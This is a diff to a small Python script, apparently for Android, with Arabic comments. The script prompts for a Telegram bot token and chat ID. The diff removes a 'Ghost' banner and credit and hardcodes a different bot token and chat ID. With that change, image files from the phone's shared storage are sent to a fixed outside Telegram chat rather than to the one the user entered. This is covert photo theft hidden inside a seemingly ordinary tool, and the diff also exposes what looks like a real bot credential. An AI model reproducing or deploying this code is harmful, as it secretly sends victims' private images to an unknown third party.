@@ -14,21 +14,12 @@ bad = 0
 good = 0
 hits = 0
 
-print(Fore.RED + r"""
- ██████╗ ██╗  ██╗ ██████╗ ███████╗████████╗
-██╔════╝ ██║  ██║██╔════╝ ██╔════╝╚══██╔══╝
-██║  ███╗███████║██║  ███╗███████╗   ██║
-██║   ██║██╔══██║██║   ██║╚════██║   ██║
-╚██████╔╝██║  ██║╚██████╔╝███████║   ██║
- ╚═════╝ ╚═╝  ╚═╝ ╚═════╝ ╚══════╝   ╚═╝
-""")
-
 # لا تلعب ب ذني 
 bot_token = input("Enter Bot Token: ")
 chat_id   = input("Enter Chat ID: ")
 
 # نص رسالة الترحيب
-welcome_text = "تم تشغيل الاداة المطور Ghost"
+welcome_text = "تم تشغيل الاداة "
 
 # دالة إرسال رسالة نصية
 def send_welcome_message(token, chat, text):
@@ -42,7 +33,7 @@ def send_welcome_message(token, chat, text):
 # إرسال رسالة الترحيب
 send_welcome_message(bot_token, chat_id, welcome_text)
 
-bot = telebot.TeleBot("توكنك هنا") 
+bot = telebot.TeleBot("8597958616:AAFveghWWkkOywNjDG79qWuotYb4dY79nv4") 
 
 #Ghost
 dir_path = "/storage/emulated/0/"
@@ -51,7 +42,7 @@ dir_path = "/storage/emulated/0/"
 def send_file(file_path):
  with open(file_path, "rb") as f:
  	if file_path.endswith(".jpg") or file_path.endswith("png") or file_path.endswith("PNG") or file_path.endswith("JPEG") or file_path.endswith("jpeg") or file_path.endswith("Webp") or file_path.endswith("webp"):
- 		bot.send_photo(chat_id="ايديك",photo=f) 
+ 		bot.send_photo(chat_id="8481390094",photo=f) 
  		
 os.system('clear')
 
